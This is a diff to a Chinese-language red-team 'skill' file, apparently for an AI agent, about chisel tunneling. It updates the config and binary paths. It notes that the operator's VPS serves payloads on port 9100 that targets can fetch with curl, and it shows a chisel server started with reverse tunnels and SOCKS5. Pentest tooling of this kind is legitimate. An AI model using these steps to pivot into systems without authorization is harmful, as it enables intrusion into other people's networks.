@@ -9,9 +9,9 @@ enabled: true
 # chisel（HTTP 隧道 / 端口转发）
 
 > **先加载 VPS 配置**：本技能里所有 `$REDTEAM_VPS_HOST` / `$VPS_USER` 都来自本机配置，
-> 首次由 `bash $DSH_HOME/redteam/setup.sh` 写入 `$DSH_HOME/.env`。每条命令前先 source 一次：
+> 首次由 `bash ~/.dsh/redteam/setup.sh` 写入 `$DSH_HOME/.env`。每条命令前先 source 一次：
 > ```bash
-> set -a; . "$DSH_HOME/.env" 2>/dev/null || . "$HOME/.dsh/.env"; set +a
+> set -a; . "${HOME}/.dsh/.env" 2>/dev/null; set +a
 > VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"; VPS="$REDTEAM_VPS_HOST"
 > ```
 > 没配过就跑一次 `setup.sh`（技能 `redteam-setup`），它同时会验证 SSH 连通性与载荷服务。
@@ -32,7 +32,7 @@ enabled: true
 
 | 文件 | 路径 |
 | --- | --- |
-| chisel（Linux amd64，服务端与客户端同一个二进制） | `$DSH_HOME/redteam/toolkit/chisel/chisel`（v1.12.0） |
+| chisel（Linux amd64，服务端与客户端同一个二进制） | `chisel`（`/usr/bin/chisel`，v1.13.0） |
 
 已同步到 VPS 载荷目录：`http://$REDTEAM_VPS_HOST:9100/`（目标可 `curl` 直接拉）。
 
@@ -41,7 +41,7 @@ enabled: true
 ```bash
 # 1) 我方 VPS 起服务端（tmux 里跑，别让 SSH 断开杀掉）
 tmux new -s chisel
-$DSH_HOME/redteam/toolkit/chisel/chisel server -p 9443 --reverse --socks5
+chisel server -p 9443 --reverse --socks5
 #    --reverse  允许客户端注册反向隧道
 #    --socks5   开启内置 SOCKS5（客户端连上后该端口即可用）
 #    可选加固：--auth user:pass   加认证，避免被扫到白用
